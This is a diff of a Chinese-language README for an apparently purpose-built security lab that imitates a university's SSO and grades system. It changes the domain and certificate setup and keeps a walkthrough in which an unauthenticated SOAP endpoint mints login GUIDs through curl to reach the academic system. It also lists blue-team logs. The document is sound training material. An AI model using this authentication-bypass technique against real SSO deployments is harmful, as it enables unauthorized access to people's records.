@@ -40,8 +40,8 @@
 ### 啟動
 
 ```bash
+cp .env.example .env           # 設定 LAB_DOMAIN、LAB_TLS、LAB_BIND
 docker compose up -d --build   # 第一次約 2–3 分鐘
-sudo scripts/hosts.sh          # 把四個主機名指到 127.0.0.1
 scripts/credentials.sh         # 查看學生帳號、藍隊帳號的密碼與三面旗標
 ```
 
@@ -49,14 +49,25 @@ scripts/credentials.sh         # 查看學生帳號、藍隊帳號的密碼與�
 
 密碼與旗標在第一次啟動時隨機產生，保存在密鑰 volume，重新啟動不會變。要指定固定值（例如每學期沿用同一組），把 `.env.example` 複製成 `.env` 後填入。
 
-Lab 的 HTTPS 憑證由 Caddy 內部 CA 簽發。學員從 `http://ca.nclu.edu.test/root.crt` 下載根憑證匯入瀏覽器或 Burp；這個網址只提供公開憑證，不含私鑰。講師也可以用 `scripts/export-ca.sh` 匯出檔案再發放。
+### 網域與憑證
+
+| 用法 | DNS | `.env` | 學員端 |
+|---|---|---|---|
+| 正式網域、正式憑證 | `www`、`sso`、`acade` 的 A 紀錄（或 `*.nclu.yuan-tw.net` 萬用紀錄）指到 Lab 主機 | `LAB_TLS=<Email>`、`LAB_BIND=0.0.0.0` | 直接開網址 |
+| 本機或內網 | 不設 DNS，學員執行 `sudo scripts/hosts.sh <Lab IP>` | `LAB_TLS=internal` | 改 hosts，從 `http://ca.nclu.yuan-tw.net/root.crt` 下載根憑證匯入瀏覽器與 Burp |
+
+- 正式憑證由 Caddy 自動向 Let's Encrypt 申請。網際網路必須連得到 Lab 主機的 80 與 443 埠，`LAB_HTTPS_PORT`、`LAB_HTTP_PORT` 要維持 443 與 80。
+- DNS 在 Cloudflare 時設成 DNS only（灰雲）。開代理會讓 `Server` 標頭變成 cloudflare、藍隊紀錄裡的來源 IP 全變成 Cloudflare 的 IP，WAF 也可能擋下 SOAP 請求。
+- 內部憑證模式下，`ca` 子網域只提供公開的根憑證，不含私鑰。講師也可以用 `scripts/export-ca.sh` 匯出檔案再發放。
+- 網域可以隨時改：修改 `LAB_DOMAIN` 後 `docker compose up -d`，seed 會同步所有 Email 與文件內的網址。
+- Lab 對外開放時，建議用防火牆只開放給上課的來源 IP，課程結束後關閉。
 
 ### 教室部署方式
 
 | 方式 | 作法 | 注意 |
 |---|---|---|
 | 每人一套（建議） | 學員在自己電腦執行上面的指令 | 互不干擾，可以放心改成績 |
-| 全班共用一套 | `.env` 設 `LAB_BIND=0.0.0.0`，學員執行 `sudo scripts/hosts.sh <講師主機 IP>` | 成績、Session、紀錄是共用的，學員彼此看得到對方的操作結果；課前與課後執行 `scripts/reset.sh` |
+| 全班共用一套 | 講師主機用正式網域與正式憑證，或學員執行 `sudo scripts/hosts.sh <講師主機 IP>` | 成績、Session、紀錄是共用的，學員彼此看得到對方的操作結果；課前與課後執行 `scripts/reset.sh` |
 
 共用時已有的保護：`b11305018`、`b11305027`、`hsiehml` 不會因密碼錯誤被鎖定，也不能自行改密碼；`lab.*` 系統參數無法修改；目標帳號的教務權限被移除時，`docker compose up -d` 會補回。
 
@@ -80,9 +91,9 @@ scripts/reset.sh
 
 | 主機 | 用途 | 技術外觀 |
 |---|---|---|
-| `www.nclu.edu.test` | 學校官網、行政單位人員名錄、計網中心文件 | Apache |
-| `sso.nclu.edu.test` | 校務單一入口、`/SSOWS/SSOGUID.asmx`、SSO 管理後台 `/Admin/` | IIS 10、ASP.NET 4 |
-| `acade.nclu.edu.test` | 教務系統 `/NCLU/` | IIS 10、ASP.NET WebForms |
+| `www.nclu.yuan-tw.net` | 學校官網、行政單位人員名錄、計網中心文件 | Apache |
+| `sso.nclu.yuan-tw.net` | 校務單一入口、`/SSOWS/SSOGUID.asmx`、SSO 管理後台 `/Admin/` | IIS 10、ASP.NET 4 |
+| `acade.nclu.yuan-tw.net` | 教務系統 `/NCLU/` | IIS 10、ASP.NET WebForms |
 
 | 帳號 | 身分 | 教務系統角色 | 用途 |
 |---|---|---|---|
@@ -102,17 +113,17 @@ scripts/reset.sh
 
 ### 1. 偵察官網
 
-- `https://www.nclu.edu.test/units/` → 行政單位 → 教務處註冊組：林雅婷的業務職掌是「學生成績登錄與管理、成績更正」，Email `linyt@nclu.edu.test`。
-- 計算機與網路中心系統發展組：陳彥宏負責「教務系統帳號權限管理、校園單一登入（SSO）子系統介接」，Email `chenyh@nclu.edu.test`。
-- 計網中心的文件 `https://www.nclu.edu.test/docs/sso-integration` 是給委外廠商的介接說明，寫出了 `SSOGUID.asmx` 的位址、四個方法、GUID 流程與帳號格式。
-- `https://www.nclu.edu.test/docs/account`：Email 前綴就是全校統一帳號。
+- `https://www.nclu.yuan-tw.net/units/` → 行政單位 → 教務處註冊組：林雅婷的業務職掌是「學生成績登錄與管理、成績更正」，Email `linyt@nclu.yuan-tw.net`。
+- 計算機與網路中心系統發展組：陳彥宏負責「教務系統帳號權限管理、校園單一登入（SSO）子系統介接」，Email `chenyh@nclu.yuan-tw.net`。
+- 計網中心的文件 `https://www.nclu.yuan-tw.net/docs/sso-integration` 是給委外廠商的介接說明，寫出了 `SSOGUID.asmx` 的位址、四個方法、GUID 流程與帳號格式。
+- `https://www.nclu.yuan-tw.net/docs/account`：Email 前綴就是全校統一帳號。
 
 ### 2. 觀察合法流程
 
-用 `b11305018` 登入 `https://sso.nclu.edu.test/Portal/Login.aspx`，點「教務系統」，在 Burp 會看到：
+用 `b11305018` 登入 `https://sso.nclu.yuan-tw.net/Portal/Login.aspx`，點「教務系統」，在 Burp 會看到：
 
 ```
-GET /Portal/Launch.aspx?sys=ACADE        → 302 Location: https://acade.nclu.edu.test:443/NCLU/Login.aspx?GUID=3f0c…
+GET /Portal/Launch.aspx?sys=ACADE        → 302 Location: https://acade.nclu.yuan-tw.net:443/NCLU/Login.aspx?GUID=3f0c…
 GET /NCLU/Login.aspx?GUID=3f0c…          → 200 Set-Cookie: .ASPXAUTH=…；body: top.location.href = 'MainFrame.aspx'
 ```
 
@@ -123,12 +134,12 @@ GET /NCLU/Login.aspx?GUID=3f0c…          → 200 Set-Cookie: .ASPXAUTH=…；b
 三條路都通：
 
 - 官網的介接文件直接寫了位址。
-- `https://sso.nclu.edu.test/robots.txt` 有 `Disallow: /SSOWS/`。
+- `https://sso.nclu.yuan-tw.net/robots.txt` 有 `Disallow: /SSOWS/`。
 - 目錄掃描找到 `/SSOWS/`（回 403），再試 `.asmx` 常見命名。
 
 ### 4. 讀 WSDL
 
-`https://sso.nclu.edu.test/SSOWS/SSOGUID.asmx?WSDL` 的 `SSOGUIDSoap` binding 中，`AuthenticateUser`、`GetUserIdByGUID`、`GetUserProfile` 都宣告了：
+`https://sso.nclu.yuan-tw.net/SSOWS/SSOGUID.asmx?WSDL` 的 `SSOGUIDSoap` binding 中，`AuthenticateUser`、`GetUserIdByGUID`、`GetUserProfile` 都宣告了：
 
 ```xml
 <soap:header message="tns:GetUserIdByGUIDAuthHeader" part="AuthHeader" use="literal" />
@@ -139,7 +150,7 @@ GET /NCLU/Login.aspx?GUID=3f0c…          → 200 Set-Cookie: .ASPXAUTH=…；b
 ### 5. 匿名鑄造 GUID
 
 ```bash
-curl -s https://sso.nclu.edu.test/SSOWS/SSOGUID.asmx \
+curl -s https://sso.nclu.yuan-tw.net/SSOWS/SSOGUID.asmx \
   -H 'Content-Type: text/xml; charset=utf-8' \
   -H 'SOAPAction: "http://tempuri.org/GetGUIDValue"' \
   --data-binary '<?xml version="1.0" encoding="utf-8"?>
@@ -159,7 +170,7 @@ curl -s https://sso.nclu.edu.test/SSOWS/SSOGUID.asmx \
 ### 6. 帶 GUID 進入教務系統
 
 ```bash
-curl -s -D - -c cookies.txt "https://acade.nclu.edu.test/NCLU/Login.aspx?GUID=5698efb0-9437-43bc-8434-e27640403df6"
+curl -s -D - -c cookies.txt "https://acade.nclu.yuan-tw.net/NCLU/Login.aspx?GUID=5698efb0-9437-43bc-8434-e27640403df6"
 ```
 
 回 200，設定 `.ASPXAUTH`，body 含 `top.location.href = 'MainFrame.aspx';`。瀏覽器做法：直接把網址貼到網址列即可登入。
@@ -214,7 +225,7 @@ solutions/run.sh --user wangsf   # 指定帳號
 
 | 來源 | 位置 | 可以看到 |
 |---|---|---|
-| SSO 管理後台總覽 | `https://sso.nclu.edu.test/Admin/Default.aspx`（`hsiehml` 登入） | 最近由 Web Service 簽發的 GUID |
+| SSO 管理後台總覽 | `https://sso.nclu.yuan-tw.net/Admin/Default.aspx`（`hsiehml` 登入） | 最近由 Web Service 簽發的 GUID |
 | GUID 簽發紀錄 | `/Admin/GuidLog.aspx?issuer=WS` | 簽發方式（PORTAL／WS）、來源 IP、校內外分類、帳號、是否已使用 |
 | Web Service 呼叫紀錄 | `/Admin/WsLog.aspx` | 每次 SOAP 呼叫的 operation、ClientId（匿名為空）、參數、User-Agent |
 | Portal 登入紀錄 | `/Admin/LoginLog.aspx` | `linyt` 當天有沒有登入入口網站 |
@@ -305,7 +316,7 @@ tests/run.sh patched   # 18/18 通過
 
 | 狀況 | 處理 |
 |---|---|
-| 瀏覽器出現憑證警告 | 匯入 `http://ca.nclu.edu.test/root.crt`；`scripts/reset.sh` 後 CA 會重新產生，要重新匯入 |
+| 瀏覽器出現憑證警告 | 內部憑證模式：匯入 `http://ca.nclu.yuan-tw.net/root.crt`，`scripts/reset.sh` 後 CA 會重新產生，要重新匯入。正式憑證模式：`docker compose logs proxy` 查看 Let's Encrypt 申請是否失敗（常見原因是 80 埠連不到或 DNS 還沒生效） |
 | 80 或 443 被占用 | `.env` 改 `LAB_HTTPS_PORT=8443`、`LAB_HTTP_PORT=8080`，網址要帶埠號 |
 | `seed` 顯示 `半初始化狀態` | `docker compose down -v` 後重新 `up` |
 | 帳號被鎖 | 以 `hsiehml` 登入 SSO 管理後台 → 帳號 → 解除鎖定。發給學員與藍隊的三個帳號不會被鎖 |
